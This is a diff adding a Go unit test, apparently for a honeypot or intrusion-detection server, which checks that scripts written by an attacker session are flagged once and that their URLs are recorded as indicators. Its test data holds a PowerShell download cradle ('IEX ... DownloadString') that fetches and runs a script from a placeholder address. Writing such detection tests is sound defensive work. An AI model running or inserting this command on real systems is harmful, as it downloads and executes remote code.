@@ -158,6 +158,31 @@ func TestScriptDropSkips(t *testing.T) {
 	}
 }
 
+// A copy of a file the session wrote and that was not read (a.txt) is read where it lands as a
+// script; a copy of an earlier script drop is not read again.
+func TestScriptDropCopyOfOwnFile(t *testing.T) {
+	s, a, log := scriptServer(t)
+	text := "IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.7/a.ps1')\r\n"
+	write := func(p string) {
+		ch := map[string]shell.Change{p: {Data: text}}
+		s.ov(a).PutFiles("bwp-fs01", ch) // as a run keeps its files before payloads reads them
+		s.payloads(a, "bwp-fs01", "windows", ch, nil)
+	}
+	write(`C:\Windows\Temp\a.txt`)
+	write(`C:\Windows\Temp\a.ps1`)
+	evs := eventsNamed(log, "script_drop")
+	if len(evs) != 1 || evs[0]["path"] != `C:\Windows\Temp\a.ps1` || !slices.Equal(scriptStrs(evs[0]["urls"]), []string{"http://198.51.100.7/a.ps1"}) {
+		t.Fatalf("script_drop: %v", evs)
+	}
+	if o := s.T.IOC.obs["url\x00http://198.51.100.7/a.ps1"]; o == nil {
+		t.Error("no URL indicator")
+	}
+	write(`C:\Windows\Temp\b.ps1`)
+	if evs := eventsNamed(log, "script_drop"); len(evs) != 1 {
+		t.Fatalf("a copy of an earlier drop was read again: %v", evs)
+	}
+}
+
 // The work is bounded: a script's text is read to its first 256 KiB (cut back to a delimiter), its
 // layers to 256 KiB, 16 indicators of a kind and 16 scripts of one call.
 func TestScriptDropBounds(t *testing.T) {
